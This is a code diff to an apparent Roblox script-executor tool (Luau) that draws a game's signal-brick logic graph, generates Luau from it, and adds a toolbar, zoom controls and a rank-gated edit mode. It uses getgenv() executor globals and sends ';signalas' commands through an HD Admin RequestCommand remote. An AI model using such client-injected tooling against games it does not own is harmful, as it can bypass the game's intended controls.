-                add("onTouch(" .. quote(sourceId) .. ", function(player, hit)")
-                addEmit(data[3], "    ", "player, hit")
-                add("end)")
+                add("onTouch(" .. quote(sourceId) .. ", " .. fnName .. ")")
             end
         elseif opcode == 3 then
-            add("onJoin(function(player)")
-            addEmit(data[2], "    ", "player")
-            add("end)")
+            add("onJoin(" .. fnName .. ")")
         elseif opcode == 4 then
-            add("onLeave(function(player)")
-            addEmit(data[2], "    ", "player")
-            add("end)")
+            add("onLeave(" .. fnName .. ")")
         elseif opcode == 5 then
-            add("onDeath(function(player)")
-            addEmit(data[2], "    ", "player")
-            add("end)")
+            add("onDeath(" .. fnName .. ")")
         elseif opcode == 6 then
-            add("onSpawn(function(player, character)")
-            addEmit(data[2], "    ", "player, character")
-            add("end)")
+            add("onSpawn(" .. fnName .. ")")
         elseif opcode == 7 then
             if data[2] == nil then
                 add("-- PromptEvent has no prompt class, so it cannot be bound.")
             else
-                add("onPrompt(" .. quote(tostring(data[2])) .. ", function(player)")
-                addEmit(data[3], "    ", "player")
-                add("end)")
+                add("onPrompt(" .. quote(tostring(data[2])) .. ", " .. fnName .. ")")
             end
         elseif opcode == 8 then
-            add("onChat(function(player, message)")
-            addEmit(data[2], "    ", "player, message")
-            add("end)")
-        elseif opcode == 101 then
-            add("local function " .. handler .. "()")
-            if data[2] ~= nil and tostring(data[2]) ~= "" then
-                add("    sendCommand(" .. quote(data[2]) .. ")")
-            else
-                add("    -- CommandExecutor has no command text")
-            end
-            add("end")
-            connectInputs(inputs, handler)
-        elseif opcode == 102 then
-            add("local function " .. handler .. "(...)")
-            add("    local args = table.pack(...)")
-            add("    task.delay(" .. tostring(tonumber(data[2]) or 0) .. ", function()")
-            addEmit(data[3], "        ", "table.unpack(args, 1, args.n)")
-            add("    end)")
-            add("end")
-            connectInputs(inputs, handler)
-        elseif opcode == 103 then
-            add("local function " .. handler .. "(...)")
-            add("    local args = table.pack(...)")
-            add("    task.spawn(function()")
-            local steps = type(data[2]) == "table" and data[2] or {}
-            local emitted = false
-            for _, step in ipairs(steps) do
-                if type(step) == "table" then
-                    local delay = tonumber(step[1]) or 0
-                    if delay > 0 then
-                        add("        task.wait(" .. tostring(delay) .. ")")
-                    end
-                    addEmit(step[2], "        ", "table.unpack(args, 1, args.n)")
-                    emitted = true
-                end
-            end
-            if not emitted then
-                add("        -- Sequencer has no steps")
-            end
-            add("    end)")
-            add("end")
-            connectInputs(inputs, handler)
-        elseif opcode == 104 then
-            add("do")
-            add("    local uses, windowStart = 0, os.clock()")
-            add("    local function " .. handler .. "(...)")
-            add("        local now = os.clock()")
-            add("        if now - windowStart >= " .. tostring(tonumber(data[4]) or 1) .. " then")
-            add("            windowStart, uses = now, 0")
-            add("        end")
-            add("        if uses < " .. tostring(tonumber(data[3]) or 1) .. " then")
-            add("            uses = uses + 1")
-            addEmit(data[2], "            ", "...")
-            add("        end")
-            add("    end")
-            connectInputs(inputs, handler)
-            add("end")
-        elseif opcode == 105 then
-            add("local function " .. handler .. "(...)")
-            add("    if math.random(1, 100) <= " .. tostring(tonumber(data[4]) or 50) .. " then")
-            addEmit(data[2], "        ", "...")
-            add("    else")
-            addEmit(data[3], "        ", "...")
-            add("    end")
-            add("end")
-            connectInputs(inputs, handler)
-        elseif opcode == 108 then
-            local operator = GATE_OPERATORS[tonumber(data[5]) or 0] or "=="
-            add("local function " .. handler .. "(...)")
-            add("    local left = getVar(" .. quote(data[2] == nil and "var" or tostring(data[2])) .. ")")
-            local rightNumber = tonumber(data[3])
-            if rightNumber ~= nil then
-                add("    local right = " .. tostring(rightNumber))
-            else
-                add("    local right = " .. quote(data[3] == nil and "" or data[3]))
-            end
-            if operator == "==" then
-                add("    local result = sameValue(left, right)")
-            else
-                add("    local leftNumber, rightNumber = tonumber(left), tonumber(right)")
-                add("    local result = leftNumber ~= nil and rightNumber ~= nil and leftNumber "
-                    .. operator .. " rightNumber")
-            end
-            add("    if result then")
-            addEmit(data[6], "        ", "")
-            add("    else")
-            addEmit(data[7], "        ", "")
-            add("    end")
-            add("end")
-            connectInputs(inputs, handler)
-        elseif opcode == 200 then
-            local buttons = type(data[3]) == "table" and data[3] or {}
-            if #buttons == 0 then
-                add("-- GUIBrick has no buttons")
-            end
-            for buttonIndex, button in ipairs(buttons) do
-                if type(button) == "table" then
-                    local label = tostring(button.t or ("Button " .. buttonIndex)):gsub("[\r\n]+", " ")
-                    if button.sI ~= nil then
-                        add("-- GUI button " .. quote(label) .. " emits " .. signal(button.sI))
-                    else
-                        add("-- GUI button " .. quote(label) .. " has no signal")
-                    end
-                end
-            end
-        else
-            add("local function " .. handler .. "(...)")
-            if #outputs == 0 then
-                add("    -- no output signal")
-            else
-                for _, id in ipairs(outputs) do
-                    add("    " .. emitCall(id, "..."))
-                end
-            end
-            add("end")
-            connectInputs(inputs, handler)
+            add("onChat(" .. fnName .. ")")
         end
     end
+    for treeIndex, members in ipairs(trees) do
+        local roots = {}
+        for _, index in ipairs(members) do
+            if not hasParent[index] then
+                roots[#roots + 1] = index
+            end
+        end
+        if #roots == 0 then
+            roots[1] = members[1]
+        end
+        local singleEvent = nil
+        if #roots == 1 then
+            local rootData = type(nodeList[roots[1]].data) == "table" and nodeList[roots[1]].data or {}
+            if eventParams[tonumber(rootData[1])] then
+                singleEvent = tonumber(rootData[1])
+            end
+        end
+        local declared, visited, body = {}, {}, {}
+        for _, rootIndex in ipairs(roots) do
+            walkNode(rootIndex, "    ", declared, visited, body)
+        end
+        local fnName = "tree_" .. treeIndex
+        add("")
+        if singleEvent then
+            add("local function " .. fnName .. "(" .. eventParams[singleEvent] .. ")")
+        else
+            add("local function " .. fnName .. "()")
+        end
+        if #body == 0 then
+            add("    -- empty tree")
+        else
+            for _, line in ipairs(body) do
+                add(line)
+            end
+        end
+        add("end")
+        for _, rootIndex in ipairs(roots) do
+            addBindings(rootIndex, fnName)
+        end
+    end
+    add("")
+    add("-- Stop from another script: getgenv().MAS_StopClientReading() stops every")
+    add("-- generated graph script started this session. The returned function")
+    add("-- stops only this one.")
+    add("if type(getgenv) == \"function\" then")
+    add("    local stops = getgenv().MAS_LogicGraphStops")
+    add("    if type(stops) ~= \"table\" then")
+    add("        stops = {}")
+    add("        getgenv().MAS_LogicGraphStops = stops")
+    add("    end")
+    add("    stops[#stops + 1] = stop")
+    add("    getgenv().MAS_StopClientReading = function()")
+    add("        for index = #stops, 1, -1 do")
+    add("            local fn = stops[index]")
+    add("            if type(fn) == \"function\" then")
+    add("                pcall(fn)")
+    add("            end")
+    add("        end")
+    add("        table.clear(stops)")
+    add("    end")
+    add("end")
+    add("return stop")
     return table.concat(lines, "\n") .. "\n"
 end
 local EMPTY_IDS = {}
@@ -4501,7 +4895,7 @@ function NS.getPortCounts(part, data)
     local classIdCount = NS.countClassIds(part)
     if opcode == 1 then
         return 1, 1
-    elseif opcode == 5 or opcode == 6 or opcode == 8 then
+    elseif opcode == 3 or opcode == 4 or opcode == 5 or opcode == 6 or opcode == 8 then
         return 0, 1
     elseif opcode == 7 then
         return 0, 1
@@ -4544,7 +4938,7 @@ function NS.getOutputSignalIds(data)
     end
     if opcode == 1 then
         add(data[3])
-    elseif opcode == 5 or opcode == 6 or opcode == 8 then
+    elseif opcode == 3 or opcode == 4 or opcode == 5 or opcode == 6 or opcode == 8 then
         add(data[2])
     elseif opcode == 7 then
         add(data[3])
@@ -5270,6 +5664,7 @@ function NS.getCommandSignalIds(data)
     return ids
 end
 local graphGui
+local graphEditMode = false
 -- Kept between rebuilds so Refresh (and reopening the graph) lands on the same
 -- window rect and camera instead of snapping back to the default view.
 -- A normal open restores the saved layout when Remember graph layout is on;
@@ -5330,6 +5725,13 @@ function NS.openLogicGraph()
     -- the graph was closed used to leave the old accent on the next open.
     ACCENT = (EditorTheme and EditorTheme.Accent) or (VLib.Theme and VLib.Theme.Accent)
         or ACCENT or Color3.fromRGB(96, 150, 255)
+    local editAllowed = false
+    if type(NS.hasBuildAccess) == "function" then
+        editAllowed = NS.hasBuildAccess()
+    end
+    if graphEditMode and not editAllowed then
+        graphEditMode = false
+    end
     local graphNodes = {}
     local parts = NS.findAllBasePartsRecursive()
     for _, part in ipairs(parts) do
@@ -5342,13 +5744,9 @@ function NS.openLogicGraph()
                 outputSignalIds[#outputSignalIds + 1] = signalId
             end
             local opcode = tonumber(data[1])
-            -- Events and GUI bricks emit signals through payload fields the
-            -- shared extractor does not know about, so add them for the graph.
-            if opcode == 3 or opcode == 4 then
-                if data[2] ~= nil then
-                    outputSignalIds[#outputSignalIds + 1] = tostring(data[2])
-                end
-            elseif opcode == 200 and type(data[3]) == "table" then
+            -- GUI bricks emit signals through payload fields the shared
+            -- extractor does not know about, so add them for the graph.
+            if opcode == 200 and type(data[3]) == "table" then
                 for _, button in ipairs(data[3]) do
                     if type(button) == "table" and button.sI ~= nil then
                         outputSignalIds[#outputSignalIds + 1] = tostring(button.sI)
@@ -5591,6 +5989,7 @@ function NS.openLogicGraph()
     background.AnchorPoint = Vector2.new(0.5, 0.5)
     -- A Refresh passes its live rect through graphPendingState; a normal open
     -- prefers the saved rect so window size/pan/zoom survive executor sessions.
+    local pendingCamera = graphPendingState ~= nil
     local layout = graphPendingState
     graphPendingState = nil
     if not layout and settings.graphRememberLayout then
@@ -5607,8 +6006,39 @@ function NS.openLogicGraph()
     header.BackgroundColor3 = Color3.fromRGB(30, 36, 50)
     header.Active = true
     header.Parent = background
+    local toolbar = Instance.new("Frame")
+    toolbar.Name = "GraphToolbar"
+    toolbar.Position = UDim2.fromOffset(0, 44)
+    toolbar.Size = UDim2.new(1, 0, 0, 38)
+    toolbar.BackgroundColor3 = Color3.fromRGB(22, 27, 39)
+    toolbar.BorderSizePixel = 0
+    toolbar.Parent = background
+    local toolbarLine = Instance.new("Frame")
+    toolbarLine.Size = UDim2.new(1, 0, 0, 1)
+    toolbarLine.Position = UDim2.new(0, 0, 1, -1)
+    toolbarLine.BackgroundColor3 = Color3.fromRGB(45, 55, 75)
+    toolbarLine.BorderSizePixel = 0
+    toolbarLine.Parent = toolbar
+    local buttonStrip = Instance.new("ScrollingFrame")
+    buttonStrip.Name = "GraphToolbarButtons"
+    buttonStrip.Position = UDim2.fromOffset(6, 0)
+    buttonStrip.Size = UDim2.new(1, -212, 1, 0)
+    buttonStrip.BackgroundTransparency = 1
+    buttonStrip.BorderSizePixel = 0
+    buttonStrip.ScrollBarThickness = 3
+    buttonStrip.ScrollBarImageColor3 = Color3.fromRGB(90, 105, 130)
+    buttonStrip.ScrollingDirection = Enum.ScrollingDirection.X
+    buttonStrip.AutomaticCanvasSize = Enum.AutomaticSize.X
+    buttonStrip.CanvasSize = UDim2.fromOffset(0, 0)
+    buttonStrip.Parent = toolbar
+    local stripLayout = Instance.new("UIListLayout")
+    stripLayout.FillDirection = Enum.FillDirection.Horizontal
+    stripLayout.VerticalAlignment = Enum.VerticalAlignment.Center
+    stripLayout.SortOrder = Enum.SortOrder.LayoutOrder
+    stripLayout.Padding = UDim.new(0, 6)
+    stripLayout.Parent = buttonStrip
     local title = Instance.new("TextLabel")
-    title.Size = UDim2.new(1, -554, 1, 0)
+    title.Size = UDim2.new(1, -100, 1, 0)
     title.Position = UDim2.fromOffset(12, 0)
     title.BackgroundTransparency = 1
     title.TextColor3 = Color3.new(1, 1, 1)
@@ -5616,7 +6046,7 @@ function NS.openLogicGraph()
     title.TextTruncate = Enum.TextTruncate.AtEnd
     title.Font = Enum.Font.Code
     title.TextSize = 18
-    title.Text = ("Logic graph • %d nodes • scroll to zoom, drag to pan, corner to resize"):format(#graphNodes)
+    title.Text = ("Logic graph • %d nodes • scroll to zoom, drag to pan, zoom buttons, corner to resize"):format(#graphNodes)
     title.Parent = header
     local baseTitle = title.Text
     -- Windows caption-style close: flat until hovered, then the red bar with
@@ -5715,12 +6145,13 @@ function NS.openLogicGraph()
     end
     local searchHolder = Instance.new("Frame")
     searchHolder.Size = UDim2.fromOffset(190, 28)
-    searchHolder.Position = UDim2.new(1, -286, 0.5, -14)
+    searchHolder.AnchorPoint = Vector2.new(1, 0.5)
+    searchHolder.Position = UDim2.new(1, -8, 0.5, 0)
     searchHolder.BackgroundColor3 = Color3.new(
         ACCENT.R * 0.16 + 0.03, ACCENT.G * 0.16 + 0.03, ACCENT.B * 0.16 + 0.035)
     searchHolder.BorderSizePixel = 0
     searchHolder.ZIndex = 2
-    searchHolder.Parent = header
+    searchHolder.Parent = toolbar
     local searchCorner = Instance.new("UICorner")
     searchCorner.CornerRadius = UDim.new(0, 6)
     searchCorner.Parent = searchHolder
@@ -5801,7 +6232,7 @@ function NS.openLogicGraph()
         helpPopup = Instance.new("Frame")
         helpPopup.Name = "SearchHelpPopup"
         helpPopup.AnchorPoint = Vector2.new(1, 0)
-        helpPopup.Position = UDim2.new(1, -16, 0, 58)
+        helpPopup.Position = UDim2.new(1, -16, 0, 88)
         helpPopup.Size = UDim2.fromOffset(340, 142)
         helpPopup.BackgroundColor3 = Color3.fromRGB(24, 29, 41)
         helpPopup.BorderSizePixel = 0
@@ -5857,7 +6288,7 @@ function NS.openLogicGraph()
     local typeButton = Instance.new("TextButton")
     typeButton.Name = "TypeFilter"
     typeButton.Size = UDim2.fromOffset(116, 28)
-    typeButton.Position = UDim2.new(1, -410, 0.5, -14)
+    typeButton.LayoutOrder = 6
     typeButton.BackgroundColor3 = Color3.new(
         ACCENT.R * 0.16 + 0.03, ACCENT.G * 0.16 + 0.03, ACCENT.B * 0.16 + 0.035)
     typeButton.BorderSizePixel = 0
@@ -5868,7 +6299,7 @@ function NS.openLogicGraph()
     typeButton.TextTruncate = Enum.TextTruncate.AtEnd
     typeButton.AutoButtonColor = false
     typeButton.ZIndex = 2
-    typeButton.Parent = header
+    typeButton.Parent = buttonStrip
     local typeCorner = Instance.new("UICorner")
     typeCorner.CornerRadius = UDim.new(0, 6)
     typeCorner.Parent = typeButton
@@ -5913,7 +6344,7 @@ function NS.openLogicGraph()
         typeCatcher = catcher
         local menu = Instance.new("ScrollingFrame")
         menu.Name = "TypeFilterMenu"
-        menu.Position = UDim2.new(1, -410, 0, 40)
+        menu.Position = UDim2.new(0, 6, 1, 4)
         menu.Size = UDim2.fromOffset(198, menuHeight)
         menu.BackgroundColor3 = Color3.fromRGB(16, 20, 29)
         menu.BackgroundTransparency = 0.02
@@ -5922,7 +6353,7 @@ function NS.openLogicGraph()
         menu.ScrollBarImageColor3 = Color3.fromRGB(90, 105, 130)
         menu.CanvasSize = UDim2.fromOffset(0, rows * 30 + 8)
         menu.ZIndex = 39
-        menu.Parent = header
+        menu.Parent = toolbar
         typeMenu = menu
         local menuCorner = Instance.new("UICorner")
         menuCorner.CornerRadius = UDim.new(0, 6)
@@ -6062,7 +6493,7 @@ function NS.openLogicGraph()
     local vacantButton = Instance.new("TextButton")
     vacantButton.Name = "VacantClassIdsButton"
     vacantButton.Size = UDim2.fromOffset(120, 28)
-    vacantButton.Position = UDim2.new(1, -538, 0.5, -14)
+    vacantButton.LayoutOrder = 1
     vacantButton.BackgroundColor3 = vacantBaseColor
     vacantButton.BorderSizePixel = 0
     vacantButton.Text = "Vacant IDs"
@@ -6072,7 +6503,7 @@ function NS.openLogicGraph()
     vacantButton.TextTruncate = Enum.TextTruncate.AtEnd
     vacantButton.AutoButtonColor = false
     vacantButton.ZIndex = 2
-    vacantButton.Parent = header
+    vacantButton.Parent = buttonStrip
     local vacantCorner = Instance.new("UICorner")
     vacantCorner.CornerRadius = UDim.new(0, 6)
     vacantCorner.Parent = vacantButton
@@ -6120,7 +6551,7 @@ function NS.openLogicGraph()
         vacantPanel = Instance.new("Frame")
         vacantPanel.Name = "VacantClassIdsWindow"
         vacantPanel.AnchorPoint = Vector2.new(1, 0)
-        vacantPanel.Position = UDim2.new(1, -16, 0, 52)
+        vacantPanel.Position = UDim2.new(1, -16, 0, 88)
         vacantPanel.Size = UDim2.fromOffset(330, 252)
         vacantPanel.BackgroundColor3 = Color3.fromRGB(24, 29, 41)
         vacantPanel.BackgroundTransparency = 0.02
@@ -6231,7 +6662,7 @@ function NS.openLogicGraph()
     local luauButton = Instance.new("TextButton")
     luauButton.Name = "ConvertToLuauButton"
     luauButton.Size = UDim2.fromOffset(96, 28)
-    luauButton.Position = UDim2.new(1, -414, 0.5, -14)
+    luauButton.LayoutOrder = 2
     luauButton.BackgroundColor3 = vacantBaseColor
     luauButton.BorderSizePixel = 0
     luauButton.Text = "→ Luau"
@@ -6240,7 +6671,7 @@ function NS.openLogicGraph()
     luauButton.TextSize = 14
     luauButton.AutoButtonColor = false
     luauButton.ZIndex = 2
-    luauButton.Parent = header
+    luauButton.Parent = buttonStrip
     local luauCorner = Instance.new("UICorner")
     luauCorner.CornerRadius = UDim.new(0, 6)
     luauCorner.Parent = luauButton
@@ -6258,7 +6689,7 @@ function NS.openLogicGraph()
     -- Logic graph JSON: a compact snapshot of the open graph that can be imported
     -- back into a build through the model/import flow. Nodes keep their current
     -- decoded data and the graph rebuilds its signal ids from that data on import.
-    local GRAPH_FOLDER = MODEL_FOLDER
+    local GRAPH_FOLDER = "MAS_Models"
     local graphJsonPanel, graphJsonSource = nil, nil
     local function graphNodeSnapshot(node)
         return {
@@ -6296,7 +6727,7 @@ function NS.openLogicGraph()
             if type(entry) ~= "table" then
                 return nil, "snapshot entry " .. index .. " is not a table"
             end
-            local partOk = type(entry.part) == "table" and entry.part:IsA("BasePart")
+            local partOk = type(entry.part) == "table"
             local dataOk = type(entry.data) == "table"
             if not partOk or not dataOk then
                 return nil, "snapshot entry " .. index .. " is missing part/data"
@@ -6313,6 +6744,7 @@ function NS.openLogicGraph()
         end
         return nodes, nil
     end
+    local closeLuauPanel, closeGraphJsonPanel, closeGraphImportPanel
     local function openGraphJsonPanel()
         closeVacantPanel()
         closeHelp()
@@ -6389,7 +6821,7 @@ function NS.openLogicGraph()
         closeCorner.Parent = closeButton
         closeButton.Activated:Connect(closeGraphJsonPanel)
     end
-    local function closeGraphJsonPanel()
+    closeGraphJsonPanel = function()
         if graphJsonPanel then
             graphJsonPanel:Destroy()
             graphJsonPanel = nil
@@ -6408,7 +6840,7 @@ function NS.openLogicGraph()
     local graphJsonButton = Instance.new("TextButton")
     graphJsonButton.Name = "ExportGraphJsonButton"
     graphJsonButton.Size = UDim2.fromOffset(92, 28)
-    graphJsonButton.Position = UDim2.new(1, -312, 0.5, -14)
+    graphJsonButton.LayoutOrder = 3
     graphJsonButton.BackgroundColor3 = vacantBaseColor
     graphJsonButton.BorderSizePixel = 0
     graphJsonButton.Text = "→ JSON"
@@ -6417,7 +6849,7 @@ function NS.openLogicGraph()
     graphJsonButton.TextSize = 14
     graphJsonButton.AutoButtonColor = false
     graphJsonButton.ZIndex = 2
-    graphJsonButton.Parent = header
+    graphJsonButton.Parent = buttonStrip
     local graphJsonCorner = Instance.new("UICorner")
     graphJsonCorner.CornerRadius = UDim.new(0, 6)
     graphJsonCorner.Parent = graphJsonButton
@@ -6439,6 +6871,90 @@ function NS.openLogicGraph()
             openGraphJsonPanel()
         end
     end)
+    -- Editing mode: only available with btools or Admin rank or higher. When
+    -- on, nodes get command editing, wiring and payload JSON editing.
+    local editToastToken = 0
+    local editToast = Instance.new("TextLabel")
+    editToast.Name = "EditToast"
+    editToast.AnchorPoint = Vector2.new(0.5, 0)
+    editToast.Position = UDim2.new(0.5, 0, 0, 48)
+    editToast.Size = UDim2.fromOffset(460, 24)
+    editToast.BackgroundColor3 = Color3.fromRGB(24, 29, 41)
+    editToast.BackgroundTransparency = 0.05
+    editToast.BorderSizePixel = 0
+    editToast.Font = Enum.Font.Gotham
+    editToast.TextSize = 12
+    editToast.TextColor3 = Color3.fromRGB(225, 235, 250)
+    editToast.TextWrapped = true
+    editToast.Visible = false
+    editToast.ZIndex = 90
+    editToast.Parent = background
+    local function showEditToast(text, ok)
+        editToastToken += 1
+        local token = editToastToken
+        editToast.Text = text
+        editToast.TextColor3 = ok == false and Color3.fromRGB(255, 186, 150) or Color3.fromRGB(180, 245, 205)
+        editToast.Visible = true
+        task.delay(3, function()
+            if editToastToken == token and editToast.Parent then
+                editToast.Visible = false
+            end
+        end)
+    end
+    local editModeButton = Instance.new("TextButton")
+    editModeButton.Name = "EditModeButton"
+    editModeButton.Size = UDim2.fromOffset(104, 28)
+    editModeButton.LayoutOrder = 5
+    editModeButton.BackgroundColor3 = vacantBaseColor
+    editModeButton.BorderSizePixel = 0
+    editModeButton.Font = Enum.Font.Gotham
+    editModeButton.TextSize = 13
+    editModeButton.TextTruncate = Enum.TextTruncate.AtEnd
+    editModeButton.AutoButtonColor = false
+    editModeButton.ZIndex = 2
+    editModeButton.Parent = buttonStrip
+    local editCorner = Instance.new("UICorner")
+    editCorner.CornerRadius = UDim.new(0, 6)
+    editCorner.Parent = editModeButton
+    local editStroke = Instance.new("UIStroke")
+    editStroke.Color = Color3.fromRGB(70, 82, 105)
+    editStroke.Thickness = 1
+    editStroke.Transparency = 0.1
+    editStroke.Parent = editModeButton
+    local function syncEditModeButton()
+        if graphEditMode then
+            editModeButton.Text = "✎ Edit: ON"
+            editModeButton.TextColor3 = Color3.new(1, 1, 1)
+            editModeButton.BackgroundColor3 = Color3.fromRGB(46, 60, 84)
+        elseif editAllowed then
+            editModeButton.Text = "✎ Edit mode"
+            editModeButton.TextColor3 = Color3.fromRGB(200, 210, 230)
+            editModeButton.BackgroundColor3 = vacantBaseColor
+        else
+            editModeButton.Text = "✎ Edit (locked)"
+            editModeButton.TextColor3 = Color3.fromRGB(120, 130, 150)
+            editModeButton.BackgroundColor3 = vacantBaseColor
+        end
+    end
+    editModeButton.MouseEnter:Connect(function()
+        if graphEditMode or editAllowed then
+            editModeButton.BackgroundColor3 = vacantHoverColor
+        end
+    end)
+    editModeButton.MouseLeave:Connect(function()
+        syncEditModeButton()
+    end)
+    editModeButton.Activated:Connect(function()
+        local allowedNow, reasonNow = NS.hasBuildAccess()
+        if not allowedNow then
+            showEditToast("Editing is locked: needs btools or Admin rank or higher (" .. tostring(reasonNow) .. ").", false)
+            return
+        end
+        editAllowed = true
+        graphEditMode = not graphEditMode
+        refreshLogicGraph()
+    end)
+    syncEditModeButton()
     -- Main logic-graph import method lives in the graph window. The Model tab
     -- routes to it, and NS.importGraphJson is the shared parser.
     local graphImportPanel, graphImportList, graphImportFiles, graphImportSelected = nil, nil, {}, 1
@@ -6736,7 +7252,7 @@ function NS.openLogicGraph()
             setImportStatus(("Found %d snapshot(s) in %s."):format(#graphImportFiles, GRAPH_FOLDER), true)
         end
     end
-    local function closeGraphImportPanel()
+    closeGraphImportPanel = function()
         if graphImportPanel then
             graphImportPanel:Destroy()
             graphImportPanel = nil
@@ -6756,8 +7272,8 @@ function NS.openLogicGraph()
     end
     local graphImportButton = Instance.new("TextButton")
     graphImportButton.Name = "ImportGraphJsonButton"
-    graphImportButton.Size = UDim2.fromOffset(84, 28)
-    graphImportButton.Position = UDim2.new(1, -224, 0.5, -14)
+    graphImportButton.Size = UDim2.fromOffset(92, 28)
+    graphImportButton.LayoutOrder = 4
     graphImportButton.BackgroundColor3 = vacantBaseColor
     graphImportButton.BorderSizePixel = 0
     graphImportButton.Text = "Import JSON"
@@ -6766,7 +7282,7 @@ function NS.openLogicGraph()
     graphImportButton.TextSize = 13
     graphImportButton.AutoButtonColor = false
     graphImportButton.ZIndex = 2
-    graphImportButton.Parent = header
+    graphImportButton.Parent = buttonStrip
     local graphImportCorner = Instance.new("UICorner")
     graphImportCorner.CornerRadius = UDim.new(0, 6)
     graphImportCorner.Parent = graphImportButton
@@ -6791,7 +7307,7 @@ function NS.openLogicGraph()
     local function openGraphImportFromModelTab()
         openGraphImportPanel()
     end
-    local function closeLuauPanel()
+    closeLuauPanel = function()
         if luauPanel then
             luauPanel:Destroy()
             luauPanel = nil
@@ -6972,8 +7488,8 @@ function NS.openLogicGraph()
             and mouse.Y >= topLeft.Y and mouse.Y <= topLeft.Y + size.Y
     end
     local viewport = Instance.new("Frame")
-    viewport.Position = UDim2.fromOffset(0, 44)
-    viewport.Size = UDim2.new(1, 0, 1, -44)
+    viewport.Position = UDim2.fromOffset(0, 82)
+    viewport.Size = UDim2.new(1, 0, 1, -82)
     viewport.BackgroundColor3 = Color3.fromRGB(18, 22, 32)
     local canvasTint = Instance.new("UIGradient")
     canvasTint.Rotation = 90
@@ -7021,6 +7537,134 @@ function NS.openLogicGraph()
         scale = scale,
         updateWireVisibility = updateGraphWireVisibility,
     }
+    -- Zoom helpers shared by the mouse wheel and the toolbar zoom buttons.
+    -- setGraphZoom keeps the world point under the cursor (or the viewport
+    -- centre when no cursor is given) fixed while the scale changes.
+    local function setGraphZoom(newScale, cursorX, cursorY)
+        local oldScale = scale.Scale
+        if newScale == oldScale then
+            return
+        end
+        if not cursorX then
+            local mouse = UserInputService:GetMouseLocation()
+            local topLeft = viewport.AbsolutePosition
+            local viewSize = viewport.AbsoluteSize
+            local mx = mouse.X - topLeft.X
+            local my = mouse.Y - topLeft.Y
+            if mx < 0 or mx > viewSize.X or my < 0 or my > viewSize.Y then
+                mx = viewSize.X / 2
+                my = viewSize.Y / 2
+            end
+            cursorX = mx
+            cursorY = my
+        end
+        local offsetX, offsetY = content.Position.X.Offset, content.Position.Y.Offset
+        content.Position = UDim2.fromOffset(
+            cursorX - (cursorX - offsetX) * newScale / oldScale,
+            cursorY - (cursorY - offsetY) * newScale / oldScale)
+        scale.Scale = newScale
+    end
+    local function zoomGraphBy(factor)
+        local newScale = math.clamp(scale.Scale * factor, 0.08, 8)
+        setGraphZoom(newScale)
+    end
+    -- A fresh open fits every node (the whole tree, roots included) inside the
+    -- canvas and centres it, so the graph never opens on empty space. Refresh
+    -- keeps the camera you were looking at.
+    local function fitGraphToView()
+        if not background.Parent then
+            return true
+        end
+        local viewSize = viewport.AbsoluteSize
+        if viewSize.X < 1 or viewSize.Y < 1 then
+            return false
+        end
+        local minX, minY, maxX, maxY
+        for index = 1, #graphNodes do
+            local position = positions[index]
+            if position then
+                local left = position.x - nodeWidth / 2
+                local right = position.x + nodeWidth / 2
+                local top = position.y - nodeHeight / 2
+                local bottom = position.y + nodeHeight / 2
+                minX = minX and math.min(minX, left) or left
+                maxX = maxX and math.max(maxX, right) or right
+                minY = minY and math.min(minY, top) or top
+                maxY = maxY and math.max(maxY, bottom) or bottom
+            end
+        end
+        if not minX then
+            return true
+        end
+        local pad = 28
+        local graphW = math.max(1, maxX - minX)
+        local graphH = math.max(1, maxY - minY)
+        local fitScale = math.clamp(math.min(
+            (viewSize.X - pad * 2) / graphW,
+            (viewSize.Y - pad * 2) / graphH
+        ), 0.08, 1)
+        scale.Scale = fitScale
+        local centreX = (minX + maxX) / 2
+        local centreY = (minY + maxY) / 2
+        content.Position = UDim2.fromOffset(
+            viewSize.X / 2 - centreX * fitScale,
+            viewSize.Y / 2 - centreY * fitScale
+        )
+        return true
+    end
+    if not pendingCamera then
+        task.spawn(function()
+            for _ = 1, 30 do
+                if fitGraphToView() then
+                    break
+                end
+                task.wait()
+            end
+        end)
+    end
+    -- Toolbar zoom buttons: Zoom Out, Zoom In and Fit. They share the same
+    -- zoom code as the mouse wheel.
+    local function makeZoomButton(text, layoutOrder, callback)
+        local zoomButton = Instance.new("TextButton")
+        zoomButton.Name = "GraphZoomButton"
+        zoomButton.Size = UDim2.fromOffset(92, 28)
+        zoomButton.LayoutOrder = layoutOrder
+        zoomButton.BackgroundColor3 = Color3.fromRGB(26, 33, 46)
+        zoomButton.BackgroundTransparency = 0.15
+        zoomButton.BorderSizePixel = 0
+        zoomButton.Text = text
+        zoomButton.TextColor3 = Color3.fromRGB(206, 220, 240)
+        zoomButton.Font = Enum.Font.Gotham
+        zoomButton.TextSize = 13
+        zoomButton.AutoButtonColor = false
+        zoomButton.ZIndex = 2
+        zoomButton.Parent = buttonStrip
+        local corner = Instance.new("UICorner")
+        corner.CornerRadius = UDim.new(0, 6)
+        corner.Parent = zoomButton
+        local stroke = Instance.new("UIStroke")
+        stroke.Color = Color3.fromRGB(70, 82, 105)
+        stroke.Thickness = 1
+        stroke.Transparency = 0.1
+        stroke.Parent = zoomButton
+        zoomButton.MouseEnter:Connect(function()
+            zoomButton.BackgroundColor3 = Color3.fromRGB(48, 62, 88)
+        end)
+        zoomButton.MouseLeave:Connect(function()
+            zoomButton.BackgroundColor3 = Color3.fromRGB(26, 33, 46)
+        end)
+        zoomButton.Activated:Connect(callback)
+        return zoomButton
+    end
+    makeZoomButton("Zoom Out", 7, function()
+        zoomGraphBy(1 / 1.2)
+    end)
+    makeZoomButton("Zoom In", 8, function()
+        zoomGraphBy(1.2)
+    end)
+    makeZoomButton("Fit", 9, function()
+        fitGraphToView()
+    end)
     -- Constellation backdrop: a few drifting dots linked to close neighbours,
     -- drawn behind the canvas so the graph is not a flat dark rectangle.
     local constellation = Instance.new("Frame")
@@ -7643,7 +8287,12 @@ function NS.openLogicGraph()
         local command = (";signalas %s %d"):format(firingPlayerName, tempSignalId)
         local _, err
         if type(NS.hdInvoke) == "function" then
-            _, err = NS.hdInvoke("RequestCommand", command)
+            local rankId, _, rankReason = NS.getLocalRank()
+            if not rankId then
+                err = "not sent, you do not have the rank here (" .. tostring(rankReason) .. ")"
+            else
+                _, err = NS.hdInvoke("RequestCommand", command)
+            end
         else
             err = "HD Admin helper is missing"
         end
@@ -7716,6 +8365,314 @@ function NS.openLogicGraph()
             fireStatusText(fireReadyText())
         end
     end)
+    local nodeEditorPanel
+    local wirePick
+    local function pointerInNodeEditor()
+        if not nodeEditorPanel or not nodeEditorPanel.Parent then
+            return false
+        end
+        local mouse = UserInputService:GetMouseLocation()
+        local topLeft, size = nodeEditorPanel.AbsolutePosition, nodeEditorPanel.AbsoluteSize
